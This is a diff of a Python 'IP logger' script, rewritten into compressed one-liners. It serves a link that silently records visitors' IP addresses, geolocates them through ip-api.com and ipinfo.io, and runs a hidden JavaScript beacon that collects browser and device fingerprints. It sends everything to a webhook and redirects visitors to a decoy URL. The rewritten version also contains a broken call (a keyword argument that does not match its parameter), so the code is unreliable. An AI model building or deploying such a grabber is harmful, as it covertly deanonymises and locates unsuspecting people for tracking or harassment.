@@ -1,193 +1,125 @@
 #!/usr/bin/env python3
-import argparse
-import datetime as dt
-import http.server
-import importlib
-import json
-import os
-import pkgutil
-import socketserver
-import sys
-import urllib.error
-import urllib.parse
-import urllib.request
-
+import argparse as ap, datetime as dt, http.server as hs, importlib as il, ipaddress as ipa, json, os, pkgutil as pu, socket as sk, socketserver as ss, sys, urllib.error as ue, urllib.parse as up, urllib.request as ur
 ROOT = os.path.dirname(os.path.abspath(__file__))
-if ROOT not in sys.path:
-    sys.path.insert(0, ROOT)
-
-
-def discover_iplog_helpers():
-    found = {}
-    pkg_dir = os.path.join(ROOT, "iplog")
-    if not os.path.isdir(pkg_dir):
-        return found
-    for _, modname, _ in pkgutil.walk_packages([pkg_dir], prefix="iplog."):
-        try:
-            mod = importlib.import_module(modname)
-        except Exception:
-            continue
-        for attr in dir(mod):
-            if attr.startswith("_"):
-                continue
-            val = getattr(mod, attr)
-            if callable(val) and any(k in attr.lower() for k in ("ip", "log", "hook", "webhook", "finger", "geo", "parse", "fmt", "format", "send", "dispatch")):
-                found[f"{modname}.{attr}"] = val
-    return found
-
-
-def post_webhook(webhook_url, record):
-    if not webhook_url:
-        return False, "no webhook"
-    payload = {
-        "content": f"`[{record['ts']}]` **IP:** `{record['ip']}` · **Path:** `{record['path']}`",
-        "embeds": [{
-            "title": "Captured Hit",
-            "fields": [
-                {"name": "IP", "value": record["ip"], "inline": True},
-                {"name": "Method", "value": record["method"], "inline": True},
-                {"name": "Path", "value": record["path"][:1024], "inline": False},
-                {"name": "User-Agent", "value": record["ua"][:1024], "inline": False},
-                {"name": "Referer", "value": record["referer"][:1024], "inline": False},
-            ],
-            "timestamp": record["ts"],
-        }],
-    }
-    req = urllib.request.Request(
-        webhook_url,
-        data=json.dumps(payload).encode("utf-8"),
-        headers={"Content-Type": "application/json", "User-Agent": "ip-logger-cli/1.0"},
-        method="POST",
-    )
+if ROOT not in sys.path: sys.path.insert(0, ROOT)
+_GC = {}
+def disc():
+    f, d = {}, os.path.join(ROOT, "iplog")
+    if not os.path.isdir(d): return f
+    for _, m, _ in pu.walk_packages([d], prefix="iplog."):
+        try: mod = il.import_module(m)
+        except Exception: continue
+        for a in dir(mod):
+            if not a.startswith("_"):
+                v = getattr(mod, a)
+                if callable(v) and any(k in a.lower() for k in ("ip", "log", "hook", "webhook", "finger", "geo", "parse", "fmt", "format", "send", "dispatch", "lookup")): f[f"{m}.{a}"] = v
+    return f
+def get_txt(u, t=5):
+    req = ur.Request(u, headers={"User-Agent": "ip-logger-cli/1.0", "Accept": "application/json,text/plain,*/*"})
+    with ur.urlopen(req, timeout=t) as r: return r.status, r.read().decode("utf-8", errors="replace")
+def cf_trace():
+    out = {}
     try:
-        with urllib.request.urlopen(req, timeout=10) as resp:
-            return True, f"http {resp.status}"
-    except urllib.error.HTTPError as e:
-        return False, f"http {e.code}"
-    except Exception as e:
-        return False, str(e)
-
-
-def make_handler(webhook_url, redirect_url, log_file, helpers):
-    class LoggerHandler(http.server.BaseHTTPRequestHandler):
-        def log_message(self, format, *args):
-            return
-
-        def _client_ip(self):
-            for hdr in ("X-Forwarded-For", "X-Real-IP", "CF-Connecting-IP"):
-                val = self.headers.get(hdr)
-                if val:
-                    return val.split(",")[0].strip()
+        s, txt = get_txt("https://1.1.1.1/cdn-cgi/trace", 5)
+        if s == 200:
+            for ln in txt.splitlines():
+                if "=" in ln: k, v = ln.split("=", 1); out[k.strip()] = v.strip()
+    except Exception as e: out["error"] = str(e)
+    return out
+def is_priv(ip_s):
+    try:
+        a = ipa.ip_address(ip_s)
+        return a.is_private or a.is_loopback or a.is_link_local or a.is_reserved or a.is_multicast
+    except ValueError: return True
+def rdns(ip_s):
+    try: return sk.gethostbyaddr(ip_s)[0]
+    except Exception: return ""
+def lookup(ip_s):
+    if ip_s in _GC: return dict(_GC[ip_s])
+    d = {"ip": ip_s, "private": is_priv(ip_s), "rdns": rdns(ip_s), "country": "", "region": "", "city": "", "isp": "", "org": "", "asn": "", "lat": None, "lon": None, "source": "none"}
+    if d["private"]: d["source"] = "local/private"; _GC[ip_s] = dict(d); return d
+    try:
+        s, raw = get_txt(f"http://ip-api.com/json/{up.quote(ip_s)}?fields=status,country,regionName,city,isp,org,as,lat,lon,query", 5)
+        if s == 200:
+            o = json.loads(raw)
+            if o.get("status") == "success":
+                d.update({"country": o.get("country", ""), "region": o.get("regionName", ""), "city": o.get("city", ""), "isp": o.get("isp", ""), "org": o.get("org", ""), "asn": o.get("as", ""), "lat": o.get("lat"), "lon": o.get("lon"), "source": "ip-api.com"})
+                _GC[ip_s] = dict(d); return d
+    except Exception: pass
+    try:
+        s, raw = get_txt(f"https://ipinfo.io/{up.quote(ip_s)}/json", 5)
+        if s == 200:
+            o = json.loads(raw); loc = (o.get("loc") or "").split(",")
+            d.update({"country": o.get("country", ""), "region": o.get("region", ""), "city": o.get("city", ""), "org": o.get("org", ""), "isp": o.get("org", ""), "asn": o.get("org", ""), "lat": loc[0] if len(loc) == 2 else None, "lon": loc[1] if len(loc) == 2 else None, "source": "ipinfo.io"})
+            _GC[ip_s] = dict(d); return d
+    except Exception: pass
+    _GC[ip_s] = dict(d); return d
+def hook(wh, rec):
+    if not wh: return False, "no webhook"
+    g = rec.get("geo") or {}; loc = ", ".join(x for x in (g.get("city"), g.get("region"), g.get("country")) if x) or ("local/private" if g.get("private") else "unknown")
+    net = g.get("asn") or g.get("org") or g.get("isp") or "unknown"; fp = rec.get("fingerprint") or {}
+    fs = [{"name": "IP", "value": rec["ip"] or "unknown", "inline": True}, {"name": "Location", "value": loc[:1024], "inline": True}, {"name": "ASN / ISP", "value": net[:1024], "inline": True}, {"name": "Reverse DNS", "value": (g.get("rdns") or "none")[:1024], "inline": True}, {"name": "Method / Path", "value": f"{rec['method']} {rec['path']}"[:1024], "inline": False}, {"name": "User-Agent", "value": (rec["ua"] or "unknown")[:1024], "inline": False}]
+    if rec.get("referer"): fs.append({"name": "Referer", "value": rec["referer"][:1024], "inline": False})
+    if fp: fs.append({"name": "Fingerprint", "value": json.dumps(fp, ensure_ascii=False)[:1024], "inline": False})
+    pl = {"content": f"`[{rec['ts']}]` **IP:** `{rec['ip']}` · **Loc:** `{loc}`", "embeds": [{"title": "ip-logger hit", "fields": fs, "timestamp": rec["ts"]}]}
+    req = ur.Request(wh, data=json.dumps(pl).encode("utf-8"), headers={"Content-Type": "application/json", "User-Agent": "ip-logger-cli/1.0"}, method="POST")
+    try:
+        with ur.urlopen(req, timeout=10) as r: return True, f"http {r.status}"
+    except ue.HTTPError as e: return False, f"http {e.code}"
+    except Exception as e: return False, str(e)
+def handler_cls(wh, red, lf, do_lk=True):
+    class H(hs.BaseHTTPRequestHandler):
+        def log_message(self, fmt, *a): return
+        def _ip(self):
+            for h in ("CF-Connecting-IP", "True-Client-IP", "X-Forwarded-For", "X-Real-IP"):
+                v = self.headers.get(h)
+                if v: return v.split(",")[0].strip()
             return self.client_address[0] if self.client_address else "0.0.0.0"
-
-        def _handle(self, method):
-            parsed = urllib.parse.urlparse(self.path)
-            qs = urllib.parse.parse_qs(parsed.query)
-            fp = {
-                k: qs[k][0]
-                for k in ("tz", "lang", "res", "plat", "cores", "mem", "fp")
-                if k in qs and qs[k]
-            }
-            rec = {
-                "ts": dt.datetime.now(dt.timezone.utc).isoformat(),
-                "ip": self._client_ip(),
-                "method": method,
-                "path": self.path,
-                "ua": self.headers.get("User-Agent", "unknown"),
-                "referer": self.headers.get("Referer", ""),
-                "accept_lang": self.headers.get("Accept-Language", ""),
-                "fingerprint": fp,
-            }
-            line = json.dumps(rec, ensure_ascii=False)
-            print(f"[{rec['ts']}] {rec['ip']} {rec['method']} {rec['path']} ua={rec['ua']!r}" + (f" fp={fp}" if fp else ""), flush=True)
-            if log_file:
-                with open(log_file, "a", encoding="utf-8") as fh:
-                    fh.write(line + "\n")
-            if webhook_url:
-                ok, status = post_webhook(webhook_url, rec)
-                if not ok:
-                    print(f"  webhook warn: {status}", file=sys.stderr, flush=True)
-
-            if parsed.path == "/collect" and fp:
-                self.send_response(204)
-                self.end_headers()
-                return
-
-            if redirect_url:
-                self.send_response(302)
-                self.send_header("Location", redirect_url)
-                self.end_headers()
+        def _run(self, m):
+            pr = up.urlparse(self.path); qs = up.parse_qs(pr.query)
+            fp = {k: qs[k][0] for k in ("tz", "lang", "res", "plat", "cores", "mem", "fp") if k in qs and qs[k]}
+            iv = self._ip(); g = lookup(iv) if do_lk else {"ip": iv, "rdns": rdns(iv)}
+            cfm = {k: self.headers.get(h, "") for k, h in (("cf_ray", "CF-Ray"), ("cf_ipcountry", "CF-IPCountry"), ("cf_visitor", "CF-Visitor")) if self.headers.get(h)}
+            rec = {"ts": dt.datetime.now(dt.timezone.utc).isoformat(), "ip": iv, "method": m, "path": self.path, "ua": self.headers.get("User-Agent", "unknown"), "referer": self.headers.get("Referer", ""), "accept_lang": self.headers.get("Accept-Language", ""), "cf_headers": cfm, "geo": g, "fingerprint": fp}
+            loc = ", ".join(x for x in (g.get("city"), g.get("region"), g.get("country")) if x) or ("local" if g.get("private") else "?")
+            asn = g.get("asn") or g.get("org") or "?"; rn = g.get("rdns") or "-"
+            print(f"[{rec['ts']}] {iv} ({loc} | {asn} | rdns={rn}) {m} {self.path} ua={rec['ua']!r}" + (f" fp={fp}" if fp else ""), flush=True)
+            if lf:
+                with open(lf, "a", encoding="utf-8") as fh: fh.write(json.dumps(rec, ensure_ascii=False) + "\n")
+            if wh:
+                ok, st = hook(wh, rec)
+                if not ok: print(f"  webhook warn: {st}", file=sys.stderr, flush=True)
+            if pr.path == "/collect" and fp: self.send_response(204); self.end_headers(); return
+            if red: self.send_response(302); self.send_header("Location", red); self.end_headers()
             else:
-                body = (
-                    "<!doctype html><html><head><meta charset='utf-8'><title>ok</title></head>"
-                    "<body><script>"
-                    "try{const p=new URLSearchParams({tz:Intl.DateTimeFormat().resolvedOptions().timeZone||'',"
-                    "lang:navigator.language||'',res:screen.width+'x'+screen.height,"
-                    "plat:navigator.platform||'',cores:navigator.hardwareConcurrency||'',"
-                    "mem:navigator.deviceMemory||''});"
-                    "navigator.sendBeacon('/collect?'+p.toString());}catch(e){}"
-                    "</script>ok</body></html>"
-                ).encode("utf-8")
-                self.send_response(200)
-                self.send_header("Content-Type", "text/html; charset=utf-8")
-                self.send_header("Content-Length", str(len(body)))
-                self.end_headers()
-                self.wfile.write(body)
-
-        def do_GET(self):
-            self._handle("GET")
-
+                b = ("<!doctype html><html><head><meta charset='utf-8'><title>ok</title></head><body><script>try{const p=new URLSearchParams({tz:Intl.DateTimeFormat().resolvedOptions().timeZone||'',lang:navigator.language||'',res:screen.width+'x'+screen.height,plat:navigator.platform||'',cores:navigator.hardwareConcurrency||'',mem:navigator.deviceMemory||''});navigator.sendBeacon('/collect?'+p.toString());}catch(e){}</script>ok</body></html>").encode("utf-8")
+                self.send_response(200); self.send_header("Content-Type", "text/html; charset=utf-8"); self.send_header("Content-Length", str(len(b))); self.end_headers(); self.wfile.write(b)
+        def do_GET(self): self._run("GET")
         def do_POST(self):
-            length = int(self.headers.get("Content-Length", "0") or "0")
-            if length > 0:
-                self.rfile.read(min(length, 65536))
-            self._handle("POST")
-
-    return LoggerHandler
-
-
-class ReusableTCPServer(socketserver.ThreadingMixIn, http.server.HTTPServer):
-    allow_reuse_address = True
-    daemon_threads = True
-
-
+            ln = int(self.headers.get("Content-Length", "0") or "0")
+            if ln > 0: self.rfile.read(min(ln, 65536))
+            self._run("POST")
+    return H
+class Srv(ss.ThreadingMixIn, hs.HTTPServer):
+    allow_reuse_address = True; daemon_threads = True
 def main():
-    p = argparse.ArgumentParser(prog="iplog_cli.py", description="Non-TUI IP logger")
-    p.add_argument("args", nargs="*", help="[webhook_url] [redirect_url]")
-    p.add_argument("--host", default="0.0.0.0")
-    p.add_argument("--port", type=int, default=5000)
-    p.add_argument("--webhook", default="")
-    p.add_argument("--redirect", default="")
-    p.add_argument("--log-file", default="hits.jsonl")
-    p.add_argument("--inspect-pkg", action="store_true")
+    p = ap.ArgumentParser(prog="iplog_cli.py")
+    p.add_argument("args", nargs="*"); p.add_argument("--host", default="0.0.0.0"); p.add_argument("--port", type=int, default=5000); p.add_argument("--webhook", default=""); p.add_argument("--redirect", default=""); p.add_argument("--log-file", default="hits.jsonl"); p.add_argument("--no-lookup", action="store_true"); p.add_argument("--cf-trace", action="store_true"); p.add_argument("--lookup", metavar="IP"); p.add_argument("--inspect-pkg", action="store_true")
     ns, unk = p.parse_known_args()
-
-    helpers = discover_iplog_helpers()
+    if ns.cf_trace: print(json.dumps(cf_trace(), indent=2)); return 0
+    if ns.lookup: print(json.dumps(lookup(ns.lookup), indent=2)); return 0
     if ns.inspect_pkg:
-        for k in sorted(helpers):
-            print(k)
+        for k in sorted(disc()): print(k)
         return 0
-
-    pos = ns.args + [u for u in unk if not u.startswith("-")]
-    webhook = ns.webhook
-    redirect = ns.redirect
-    if len(pos) >= 1 and not webhook:
+    pos = ns.args + [u for u in unk if not u.startswith("-")]; wh, red = ns.webhook, ns.redirect
+    if len(pos) >= 1 and not wh:
         if pos[0].startswith("http"):
-            webhook = pos[0]
-            if len(pos) >= 2 and not redirect:
-                redirect = pos[1]
-        elif not redirect:
-            redirect = pos[0]
-
-    print(f"listening on http://{ns.host}:{ns.port} | webhook={'yes' if webhook else 'no'} | redirect={redirect or 'none'} | log={ns.log_file}", flush=True)
-    handler = make_handler(webhook, redirect, ns.log_file, helpers)
-    with ReusableTCPServer((ns.host, ns.port), handler) as srv:
-        try:
-            srv.serve_forever()
-        except KeyboardInterrupt:
-            print("\nstopped", flush=True)
+            wh = pos[0]
+            if len(pos) >= 2 and not red: red = pos[1]
+        elif not red: red = pos[0]
+    print(f"listening on http://{ns.host}:{ns.port} | lookup={'off' if ns.no_lookup else 'on'} | webhook={'yes' if wh else 'no'} | redirect={red or 'none'} | log={ns.log_file}", flush=True)
+    with Srv((ns.host, ns.port), handler_cls(wh, red, ns.log_file, do_lookup=not ns.no_lookup)) as s:
+        try: s.serve_forever()
+        except KeyboardInterrupt: print("\nstopped", flush=True)
     return 0
-
-
-if __name__ == "__main__":
-    sys.exit(main())
+if __name__ == "__main__": sys.exit(main())
